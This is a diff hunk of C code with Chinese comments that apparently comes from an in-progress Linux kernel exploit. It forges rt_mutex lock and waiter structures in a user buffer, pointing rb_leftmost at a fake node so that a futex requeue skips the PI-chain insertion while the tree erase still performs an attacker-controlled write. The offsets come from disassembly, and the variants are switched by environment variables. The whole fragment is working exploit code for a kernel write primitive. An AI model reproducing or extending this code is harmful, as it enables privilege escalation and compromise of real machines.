@@ -2764,8 +2764,13 @@ static void stamp_waiter(void)
             /* ★A592: leftmost 设成 waiter 自身 —— 反汇编 +0x7e4 的退出路径要求
              * leftmost->lock == lock（waiter+0x38 已是 lk ✓）且 leftmost->task 可唤醒
              * （waiter+0x30 = g_task ✓）⇒ 走 +0x820 wake_up_process → +0x828 unlock_irq → 干净返回。 */
-            *(uint64_t *)(buf + 0x40) = getenv("G12_LM_WAITER")
-                ? (g_stack_base + g_waiter_off) : 0;   /* lk+0x18 rb_leftmost */
+            /* ★A612: leftmost 若指向 waiter 自身，requeue 后 waiter==top_waiter(lock) 成立，
+             * 就会走 rt_mutex_dequeue_pi/enqueue_pi（chain+0x5dc 的插入）→ fault 0x8。
+             * 改为指向页内另一个假节点（buf+0x50）：prerequeue_top == top == 假节点，
+             * 两个 pi 分支都不成立 ⇒ 跳过 pi 插入，同时 erase 仍走 +0x78 完成写入。 */
+            *(uint64_t *)(buf + 0x40) = getenv("G12_LM_FAKE")
+                ? (_bufa + 0x50UL)
+                : (getenv("G12_LM_WAITER") ? (g_stack_base + g_waiter_off) : 0);
             *(uint64_t *)(buf + 0x48) = getenv("G12_OWNER_TASK")
                 ? (uint64_t)g_task : 0;        /* lk+0x20 owner（★A587: 可设成合法 task 让唤醒路径通过） */
             *(uint64_t *)(buf + 0x80) = _proto; /* waiter.pc = 写入值 */
